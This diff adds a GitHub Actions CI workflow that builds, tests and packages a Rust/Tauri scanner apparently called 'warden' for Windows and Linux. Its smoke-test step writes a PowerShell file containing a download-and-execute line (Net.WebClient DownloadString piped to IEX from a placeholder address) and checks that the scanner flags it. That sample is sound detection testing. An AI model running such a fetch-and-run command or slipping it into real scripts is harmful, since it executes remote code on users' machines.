@@ -1,0 +1,75 @@
+name: CI
+
+on:
+  push:
+    branches: [main]
+  pull_request:
+  workflow_dispatch:
+
+env:
+  CARGO_TERM_COLOR: always
+
+jobs:
+  windows:
+    name: Windows build and tests
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: dtolnay/rust-toolchain@stable
+        with:
+          components: clippy
+
+      - uses: Swatinem/rust-cache@v2
+
+      - name: Clippy
+        run: cargo clippy --workspace --all-targets -- -D warnings
+
+      - name: Tests
+        run: cargo test --workspace -- --nocapture
+
+      - name: Build CLI
+        run: cargo build --release -p warden-cli
+
+      - name: Smoke test the CLI
+        shell: pwsh
+        run: |
+          $exe = "target\release\warden.exe"
+          & $exe --version
+          & $exe status
+          New-Item -ItemType Directory -Force smoke | Out-Null
+          Set-Content smoke\helper.ps1 '$c = New-Object Net.WebClient; IEX $c.DownloadString("http://198.51.100.7/x")'
+          & $exe scan custom smoke
+          if ($LASTEXITCODE -ne 1) { throw "expected the suspicious script to be found (exit 1), got $LASTEXITCODE" }
+
+      - name: Install Tauri CLI
+        run: cargo install tauri-cli --version "^2" --locked
+
+      - name: Build installer
+        working-directory: app/src-tauri
+        run: cargo tauri build
+
+      - name: Upload installers
+        uses: actions/upload-artifact@v4
+        with:
+          name: warden-windows-installers
+          path: |
+            target/release/bundle/nsis/*.exe
+            target/release/bundle/msi/*.msi
+          if-no-files-found: error
+
+      - name: Upload CLI
+        uses: actions/upload-artifact@v4
+        with:
+          name: warden-cli-windows
+          path: target/release/warden.exe
+
+  linux:
+    name: Linux tests (core)
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: dtolnay/rust-toolchain@stable
+      - uses: Swatinem/rust-cache@v2
+      - name: Tests
+        run: cargo test -p warden-core -p warden-cli
